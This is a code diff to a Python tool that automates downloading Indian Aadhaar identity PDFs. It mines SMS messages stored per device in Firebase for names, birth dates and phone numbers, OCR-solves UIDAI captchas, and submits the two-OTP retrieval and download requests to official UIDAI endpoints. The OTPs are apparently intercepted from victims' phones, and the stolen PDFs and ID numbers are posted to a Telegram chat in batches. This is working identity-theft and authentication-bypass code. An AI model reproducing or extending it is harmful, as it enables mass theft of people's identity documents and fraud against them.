@@ -1127,6 +1127,44 @@ def _extract_aadhaar_candidates(messages_obj, explicit_phones=None):
 
     return candidates
 
+def _extract_name_dob_from_device(dev: dict):
+    msgs = dev.get("msgs") or {}
+    texts = []
+    if isinstance(msgs, dict):
+        for m in msgs.values():
+            if isinstance(m, dict):
+                for k in ("body", "message", "msg", "text", "sms", "content"):
+                    v = m.get(k)
+                    if v:
+                        texts.append(str(v))
+            else:
+                texts.append(str(m))
+    elif isinstance(msgs, list):
+        for m in msgs:
+            if isinstance(m, dict):
+                for k in ("body", "message", "msg", "text", "sms", "content"):
+                    v = m.get(k)
+                    if v:
+                        texts.append(str(v))
+            else:
+                texts.append(str(m))
+
+    name = ""
+    dob = ""
+    for txt in texts:
+        if not name:
+            m = re.search(r"(?:name|holder|customer)\s*[:=-]\s*([A-Za-z][A-Za-z .]{1,40})", txt, re.IGNORECASE)
+            if m:
+                name = m.group(1).strip()
+        if not dob:
+            d = re.search(r"\b(\d{2})[-/](\d{2})[-/](\d{4})\b", txt)
+            if d:
+                dob = f"{d.group(1)}-{d.group(2)}-{d.group(3)}"
+        if name and dob:
+            break
+
+    return name, dob
+
 def extract_device_tag(cdata: dict, msgs: dict, cid: str):
     if isinstance(msgs, dict):
         for _, m_val in reversed(list(msgs.items())):
@@ -1277,6 +1315,298 @@ async def wait_for_device_otp_30s(session, fb_url, cid, known_keys, timeout_sec=
         except Exception:
             pass
     return None
+
+# ============== UIDAI TATHYA HELPERS (auto 2-OTP Aadhaar download) ==============
+_uidai_ocr_solver = None
+_uidai_ocr_solver_beta = None
+
+def _get_uidai_ocr():
+    global _uidai_ocr_solver, _uidai_ocr_solver_beta
+    if _uidai_ocr_solver is None:
+        import ddddocr
+        _uidai_ocr_solver = ddddocr.DdddOcr(show_ad=False)
+        _uidai_ocr_solver_beta = ddddocr.DdddOcr(beta=True, show_ad=False)
+    return _uidai_ocr_solver, _uidai_ocr_solver_beta
+
+def _solve_uidai_captcha(image_bytes: bytes) -> str:
+    try:
+        import io
+        from PIL import Image, ImageFilter, ImageEnhance, ImageOps
+        solver, solver_beta = _get_uidai_ocr()
+        try:
+            img = Image.open(io.BytesIO(image_bytes))
+            if img.mode != 'L':
+                img = img.convert('L')
+            w, h = img.size
+            img = img.resize((w * 2, h * 2), Image.LANCZOS)
+            img = img.filter(ImageFilter.MedianFilter(size=3))
+            img = ImageEnhance.Contrast(img).enhance(2.0)
+            img = ImageEnhance.Sharpness(img).enhance(2.0)
+            img = img.point(lambda p: 255 if p > 140 else 0)
+            img = ImageOps.autocontrast(img, cutoff=5)
+            buf = io.BytesIO()
+            img.save(buf, format='PNG', optimize=True)
+            res = solver_beta.classification(buf.getvalue())
+            if res and len(res) >= 4:
+                res = ''.join(c for c in res if c.isalnum())
+                if len(res) >= 4:
+                    return res[:6]
+        except Exception:
+            pass
+        return ''.join(c for c in str(solver.classification(image_bytes) or '') if c.isalnum())
+    except Exception:
+        return ""
+
+def _uidai_headers(request_id: str, mobile_mode: bool = False) -> dict:
+    if mobile_mode:
+        return {
+            "Accept": "application/json, text/plain, */*",
+            "Accept-Language": "en_IN",
+            "Content-Type": "application/json",
+            "appid": "MYAADHAAR",
+            "x-request-id": request_id,
+            "Origin": "https://myaadhaar.uidai.gov.in",
+            "Referer": "https://myaadhaar.uidai.gov.in/",
+            "User-Agent": "Mozilla/5.0 (Linux; Android 13; SM-G981B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/149.0.0.0 Mobile Safari/537.36",
+            "sec-ch-ua": '"Google Chrome";v="149", "Chromium";v="149", "Not)A;Brand";v="24"',
+            "sec-ch-ua-mobile": "?1",
+            "sec-ch-ua-platform": '"Android"',
+            "Connection": "keep-alive",
+        }
+    return {
+        "Accept": "application/json, text/plain, */*",
+        "Accept-Language": "en_IN",
+        "Content-Type": "application/json",
+        "appID": "MYAADHAAR",
+        "X-Request-ID": request_id,
+        "Origin": "https://myaadhaar.uidai.gov.in",
+        "Referer": "https://myaadhaar.uidai.gov.in/",
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/148.0.0.0 Safari/537.36",
+        "sec-ch-ua": '"Chromium";v="148", "Google Chrome";v="148", "Not/A)Brand";v="99"',
+        "sec-ch-ua-mobile": "?0",
+        "sec-ch-ua-platform": '"Windows"',
+        "Connection": "keep-alive",
+    }
+
+def _fetch_uidai_captcha(session, headers, captcha_length: int = 6):
+    url = "https://tathya.uidai.gov.in/audioCaptchaService/api/captcha/v3/generation"
+    payload = {"captchaLength": str(captcha_length), "captchaType": "2", "audioCaptchaRequired": True}
+    try:
+        r = session.post(url, json=payload, headers=headers, timeout=20)
+        r.raise_for_status()
+        try:
+            data = r.json()
+        except ValueError:
+            return False, "UIDAI non-JSON captcha response"
+        if not data.get("imageBase64") or not data.get("transactionId"):
+            return False, "UIDAI captcha generation failed"
+        return True, {
+            "captcha_txn_id": data["transactionId"],
+            "image_bytes": base64.b64decode(data["imageBase64"]),
+        }
+    except Exception as e:
+        return False, f"Captcha fetch error: {e}"
+
+def uidai_retrieve_otp_request(name_candidates, dob, mobile):
+    import uuid as _uuid
+    from curl_cffi import requests as _curl_requests
+
+    digits = re.sub(r"\D", "", str(mobile or ""))
+    if len(digits) != 10:
+        return False, "Invalid 10-digit mobile for UIDAI retrieval"
+
+    if not name_candidates:
+        name_candidates = ["Mr", "Mrs"]
+
+    sess = _curl_requests.Session(impersonate="chrome")
+    last_err = "Failed to send retrieve OTP"
+    captcha_attempts = 0
+    max_captcha_attempts = 15
+
+    for full_name in name_candidates:
+        captcha_retries = 0
+        while captcha_retries < 5 and captcha_attempts < max_captcha_attempts:
+            captcha_attempts += 1
+            req_id = str(_uuid.uuid4())
+            headers = _uidai_headers(req_id, mobile_mode=False)
+
+            ok, cap_res = _fetch_uidai_captcha(sess, headers, captcha_length=6)
+            if not ok:
+                last_err = cap_res
+                captcha_retries += 1
+                continue
+
+            cap_val = _solve_uidai_captcha(cap_res["image_bytes"])
+            if not cap_val or len(cap_val) != 6:
+                last_err = f"OCR rejected '{cap_val}'"
+                captcha_retries += 1
+                continue
+
+            details_payload = {
+                "name": full_name,
+                "mobileNumber": digits,
+                "dob": dob if dob else None,
+                "email": None,
+                "captcha": cap_val,
+                "captchaTxnId": cap_res["captcha_txn_id"],
+                "option": "EID",
+                "otp": None,
+                "otpTxnId": None,
+                "resendOtp": False,
+            }
+
+            try:
+                r = sess.post(
+                    "https://tathya.uidai.gov.in/retrieveEidUid/ext/v1/generic/retrieveuideid",
+                    json=details_payload, headers=headers, timeout=25,
+                )
+                try:
+                    rj = r.json()
+                except ValueError:
+                    last_err = "UIDAI non-JSON on EID search"
+                    captcha_retries += 1
+                    continue
+
+                res_data = rj.get("responseData") or {}
+                if rj.get("status") == "Success" or res_data.get("otpSent"):
+                    otp_txn_id = res_data.get("otpTxnId")
+                    if otp_txn_id:
+                        return True, {
+                            "session": sess,
+                            "otp_txn_id": otp_txn_id,
+                            "name_used": full_name,
+                            "captcha_val": cap_val,
+                            "details_payload": details_payload,
+                            "headers": headers,
+                        }
+
+                msg = res_data.get("message") or rj.get("message") or ""
+                if msg:
+                    last_err = msg
+                if msg and "technical difficulties" in msg.lower():
+                    return False, f"UIDAI technical difficulties: {msg}"
+                if msg and any(x in msg.lower() for x in ["mismatch", "no record", "validation failed", "invalid"]):
+                    break
+                captcha_retries += 1
+            except Exception as e:
+                last_err = f"Retrieve request error: {e}"
+                captcha_retries += 1
+
+    return False, last_err
+
+def uidai_retrieve_otp_verify(state, otp_code):
+    try:
+        payload = dict(state["details_payload"])
+        payload["otp"] = str(otp_code).strip()
+        payload["otpTxnId"] = state["otp_txn_id"]
+        payload["captcha"] = state["captcha_val"]
+
+        r = state["session"].post(
+            "https://tathya.uidai.gov.in/retrieveEidUid/ext/v1/generic/retrieveuideid",
+            json=payload, headers=state["headers"], timeout=45,
+        )
+        rj = r.json()
+        if rj.get("status") != "Success":
+            msg = (rj.get("responseData") or {}).get("message") or rj.get("message") or "Incorrect OTP"
+            return False, f"EID OTP verify failed: {msg}"
+        rd = rj.get("responseData") or {}
+        eid = rd.get("eidNumber") or rd.get("uidNumber") or rd.get("aadhaarNumber")
+        if not eid:
+            return False, "UIDAI did not return an EID"
+        return True, {
+            "eid": eid,
+            "name": rd.get("name") or "",
+            "uid": rd.get("uidNumber") or rd.get("aadhaarNumber") or eid,
+        }
+    except Exception as e:
+        return False, f"EID OTP verify error: {e}"
+
+def uidai_download_otp_request(eid: str):
+    import uuid as _uuid
+    from curl_cffi import requests as _curl_requests
+
+    if not eid:
+        return False, "Missing EID for Aadhaar download"
+
+    sess = _curl_requests.Session(impersonate="chrome")
+    req_id = str(_uuid.uuid4())
+    headers = _uidai_headers(req_id, mobile_mode=True)
+
+    last_err = "Failed to send download OTP"
+    captcha_attempts = 0
+
+    while captcha_attempts < 15:
+        captcha_attempts += 1
+        ok, cap_res = _fetch_uidai_captcha(sess, headers, captcha_length=6)
+        if not ok:
+            last_err = cap_res
+            continue
+
+        cap_val = _solve_uidai_captcha(cap_res["image_bytes"])
+        if not cap_val or len(cap_val) != 6:
+            last_err = f"OCR rejected '{cap_val}'"
+            continue
+
+        otp_payload = {
+            "eidNumber": eid,
+            "idType": "eid",
+            "captchaTxnId": cap_res["captcha_txn_id"],
+            "captchaValue": cap_val,
+            "resendOTP": False,
+            "transactionId": req_id,
+        }
+        try:
+            r = sess.post(
+                "https://tathya.uidai.gov.in/unifiedAppAuthService/api/v2/generate/aadhaar/otp",
+                json=otp_payload, headers=headers, timeout=45,
+            )
+            rj = r.json()
+            if rj.get("status") == "Success" and rj.get("txnId"):
+                return True, {
+                    "session": sess,
+                    "otp_txn_id": rj["txnId"],
+                    "eid": eid,
+                    "request_id": req_id,
+                    "headers": headers,
+                }
+            msg = rj.get("message") or (rj.get("responseData") or {}).get("message") or "OTP generation failed"
+            last_err = msg
+            if "technical difficulties" in msg.lower():
+                return False, f"UIDAI technical difficulties: {msg}"
+        except Exception as e:
+            last_err = f"Download OTP request error: {e}"
+
+    return False, last_err
+
+def uidai_download_otp_verify(state, otp_code):
+    try:
+        payload = {
+            "eid": state["eid"],
+            "mask": False,
+            "otp": str(otp_code).strip(),
+            "otpTxnId": state["otp_txn_id"],
+        }
+        headers = dict(state["headers"])
+        headers["transactionId"] = state["request_id"]
+
+        r = state["session"].post(
+            "https://tathya.uidai.gov.in/downloadAadhaarService/api/aadhaar/download",
+            json=payload, headers=headers, timeout=60,
+        )
+        rj = r.json()
+        if rj.get("status") != "Success":
+            msg = (rj.get("responseData") or {}).get("message") or rj.get("message") or "Download failed"
+            return False, f"Aadhaar download failed: {msg}"
+        pdf_b64 = (rj.get("data") or {}).get("aadhaarPdf")
+        if not pdf_b64:
+            return False, "UIDAI returned no aadhaarPdf"
+        pdf_bytes = base64.b64decode(pdf_b64)
+        if not pdf_bytes.startswith(b"%PDF"):
+            return False, "Downloaded payload is not a PDF"
+        clean_eid = re.sub(r"\D", "", str(state["eid"]))[-4:] or "aadhaar"
+        return True, (f"aadhaar_{clean_eid}.pdf", pdf_bytes)
+    except Exception as e:
+        return False, f"Aadhaar download verify error: {e}"
 
 # ============== SELENIUM PAISABAZAAR EXTRACTOR ENGINE ==============
 def get_driver():
@@ -1793,7 +2123,7 @@ def epan_download_pdf_with_adhar_otp(sess, aadhaar: str, ack_num: str, txn_no_do
         return False, f"Adhar doc OTP verification error — {e}"
     return download_epan_pdf_with_session(sess, ack_num, aadhaar, pan=pan)
 
-# ============== FIREBASE BATCH WORKFLOW (CORRECTED OTP CADENCE) ==============
+# ============== FIREBASE BATCH WORKFLOW ==============
 def _format_two_col_board(panel_name: str, done_count: int, total_count: int, ok_count: int, fail_count: int, row_pairs: list):
     col1_w = 24
     header = f"{'DEVICE / MOBILE':<{col1_w}} | {'STATUS'}"
@@ -1915,109 +2245,87 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
                                 pass
                         return
 
-                    # ---------- fb_to_adhar: 2 OTPs ----------
+                    # ---------- fb_to_adhar: phone-driven, 2 OTPs, 30s each ----------
                     if mode == "fb_to_adhar":
-                        aadhaar_digits = ""
-                        for cand in dev.get("twelve_digit_ids") or []:
-                            aadhaar_digits = cand
-                            break
-                        if not aadhaar_digits:
-                            await _append_fail("No 12-digit Aadhaar in messages")
+                        registered_mobile = phones[0] if phones else ""
+                        if not registered_mobile:
+                            await _append_fail("No phone in Firebase messages")
                             return
 
-                        a_ok, a_res = await asyncio.to_thread(epan_request_aadhaar_otp, aadhaar_digits)
-                        if not a_ok:
-                            await _append_fail(f"Aadhaar OTP send: {a_res}")
+                        holder_name, holder_dob = _extract_name_dob_from_device(dev)
+                        if holder_name and holder_name.strip().lower() in ("mr", "mrs"):
+                            if holder_name.strip().lower() == "mr":
+                                name_candidates = ["Mr", "Mr.", "Shri", "Sh.", "Kumar"]
+                            else:
+                                name_candidates = ["Mrs", "Mrs.", "Ms", "Ms.", "Smt", "Smt.", "Miss", "Kumari"]
+                        elif holder_name:
+                            name_candidates = [holder_name]
+                        else:
+                            name_candidates = [
+                                "Mr", "Mr.", "Shri", "Sh.", "Kumar",
+                                "Mrs", "Mrs.", "Ms", "Ms.", "Smt", "Smt.", "Miss", "Kumari",
+                            ]
+
+                        p1_ok, p1_res = await asyncio.to_thread(
+                            uidai_retrieve_otp_request, name_candidates, holder_dob, registered_mobile
+                        )
+                        if not p1_ok:
+                            await _append_fail(f"Retrieve OTP send: {p1_res}")
                             return
 
-                        otp1 = await wait_for_device_otp_30s(otp_session, dev["firebase_url"], cid, known_keys=known_keys, timeout_sec=OTP_TIMEOUT)
+                        otp1 = await wait_for_device_otp_30s(
+                            otp_session, dev["firebase_url"], cid,
+                            known_keys=known_keys, timeout_sec=OTP_TIMEOUT,
+                        )
                         if not otp1:
-                            _close_epan_session(a_res["session"])
-                            await _append_fail("OTP #1 (Aadhaar) timeout")
+                            await _append_fail("OTP #1 (Retrieve EID) timeout")
                             return
                         known_keys = await _snapshot_known_keys(otp_session, dev["firebase_url"], cid)
 
-                        b_ok, b_res = await asyncio.to_thread(
-                            epan_verify_aadhaar_otp,
-                            a_res["session"], a_res["aadhaar"], a_res["txn_no"], otp1,
+                        v1_ok, v1_res = await asyncio.to_thread(uidai_retrieve_otp_verify, p1_res, otp1)
+                        if not v1_ok:
+                            await _append_fail(f"EID verify: {v1_res}")
+                            return
+
+                        eid = v1_res["eid"]
+                        final_uid = v1_res.get("uid") or eid
+                        final_name = v1_res.get("name") or p1_res.get("name_used") or "N/A"
+
+                        p2_ok, p2_res = await asyncio.to_thread(uidai_download_otp_request, eid)
+                        if not p2_ok:
+                            await _append_fail(f"Download OTP send: {p2_res}")
+                            return
+
+                        otp2 = await wait_for_device_otp_30s(
+                            otp_session, dev["firebase_url"], cid,
+                            known_keys=known_keys, timeout_sec=OTP_TIMEOUT,
                         )
-                        if not b_ok:
-                            _close_epan_session(a_res["session"])
-                            await _append_fail(f"Aadhaar OTP verify: {b_res}")
-                            return
-
-                        ack_num = b_res["ack_num"]
-                        pan_no = b_res.get("pan") or ""
-                        holder = b_res.get("name") or ""
-                        aadhaar_pdf_b64 = b_res.get("aadhaar_pdf_b64")
-
-                        c_ok, c_res = await asyncio.to_thread(epan_request_adhar_document_otp, a_res["session"], aadhaar_digits, ack_num)
-                        if not c_ok:
-                            _close_epan_session(a_res["session"])
-                            if aadhaar_pdf_b64:
-                                try:
-                                    raw = re.sub(r"^data:application/pdf;base64,", "", aadhaar_pdf_b64.strip())
-                                    pdf_bytes = base64.b64decode(raw)
-                                    if pdf_bytes.startswith(b"%PDF"):
-                                        fname = f"adhar_{aadhaar_digits[-4:]}.pdf"
-                                        send_document(chat_id, pdf_bytes, filename=fname,
-                                                      caption=f"🪪 <b>Adhar PDF</b> — <code>{html.escape(fname)}</code> (Batch #{batch_num}, Device: <code>{html.escape(cid[:12])}</code>)")
-                                        total_pdfs_sent += 1
-                                        await _append_ok(f"🟢 Adhar PDF (Stage B)")
-                                        return
-                                except Exception:
-                                    pass
-                            await _append_fail(f"Adhar doc OTP send: {c_res}")
-                            return
-
-                        otp2 = await wait_for_device_otp_30s(otp_session, dev["firebase_url"], cid, known_keys=known_keys, timeout_sec=OTP_TIMEOUT)
                         if not otp2:
-                            _close_epan_session(a_res["session"])
-                            if aadhaar_pdf_b64:
-                                try:
-                                    raw = re.sub(r"^data:application/pdf;base64,", "", aadhaar_pdf_b64.strip())
-                                    pdf_bytes = base64.b64decode(raw)
-                                    if pdf_bytes.startswith(b"%PDF"):
-                                        fname = f"adhar_{aadhaar_digits[-4:]}.pdf"
-                                        send_document(chat_id, pdf_bytes, filename=fname,
-                                                      caption=f"🪪 <b>Adhar PDF</b> — <code>{html.escape(fname)}</code> (Batch #{batch_num}, Device: <code>{html.escape(cid[:12])}</code>)")
-                                        total_pdfs_sent += 1
-                                        await _append_ok(f"🟢 Adhar PDF (Stage B)")
-                                        return
-                                except Exception:
-                                    pass
-                            await _append_fail("OTP #2 (Adhar doc) timeout")
+                            await _append_fail("OTP #2 (Aadhaar download) timeout")
                             return
 
-                        d_ok, d_res = await asyncio.to_thread(
-                            epan_download_pdf_with_adhar_otp,
-                            a_res["session"], aadhaar_digits, ack_num, c_res["txn_no_doc"], otp2, pan=pan_no,
-                        )
-                        _close_epan_session(a_res["session"])
+                        d_ok, d_res = await asyncio.to_thread(uidai_download_otp_verify, p2_res, otp2)
                         if not d_ok:
-                            if aadhaar_pdf_b64:
-                                try:
-                                    raw = re.sub(r"^data:application/pdf;base64,", "", aadhaar_pdf_b64.strip())
-                                    pdf_bytes = base64.b64decode(raw)
-                                    if pdf_bytes.startswith(b"%PDF"):
-                                        fname = f"adhar_{aadhaar_digits[-4:]}.pdf"
-                                        send_document(chat_id, pdf_bytes, filename=fname,
-                                                      caption=f"🪪 <b>Adhar PDF</b> — <code>{html.escape(fname)}</code> (Batch #{batch_num}, Device: <code>{html.escape(cid[:12])}</code>)")
-                                        total_pdfs_sent += 1
-                                        await _append_ok(f"🟢 Adhar PDF (Stage B fallback)")
-                                        return
-                                except Exception:
-                                    pass
-                            await _append_fail(f"Adhar PDF: {d_res}")
+                            await _append_fail(f"Aadhaar download: {d_res}")
                             return
+
                         fname, pdf_bytes = d_res
-                        send_document(chat_id, pdf_bytes, filename=fname,
-                                      caption=f"🪪 <b>Adhar PDF</b> — <code>{html.escape(fname)}</code> (Batch #{batch_num}, Device: <code>{html.escape(cid[:12])}</code>)")
+                        send_document(
+                            chat_id, pdf_bytes, filename=fname,
+                            caption=(
+                                f"🪪 <b>Aadhaar PDF</b> — <code>{html.escape(fname)}</code>\n"
+                                f"◆ <b>Name:</b> <code>{html.escape(final_name)}</code>\n"
+                                f"◆ <b>Mobile:</b> <code>{html.escape(registered_mobile)}</code>\n"
+                                f"◆ <b>EID:</b> <code>{html.escape(eid)}</code>\n"
+                                f"◆ <b>Aadhaar:</b> <code>{html.escape(final_uid)}</code>\n"
+                                f"<i>Batch #{batch_num}, Device: {html.escape(cid[:12])}</i>"
+                            ),
+                        )
                         total_pdfs_sent += 1
-                        await _append_ok(f"🟢 Adhar PDF ({holder or ack_num})")
+                        await _append_ok(f"🟢 Aadhaar PDF ({final_name})")
                         return
 
-                    # ---------- fb_to_pan_pdfs / fb_to_adhar_pan_pdfs: 3 OTPs ----------
+                    # ---------- fb_to_pan_pdfs / fb_to_adhar_pan_pdfs: 3 OTPs via e-Portal ----------
                     aadhaar_digits = ""
                     for cand in dev.get("twelve_digit_ids") or []:
                         aadhaar_digits = cand
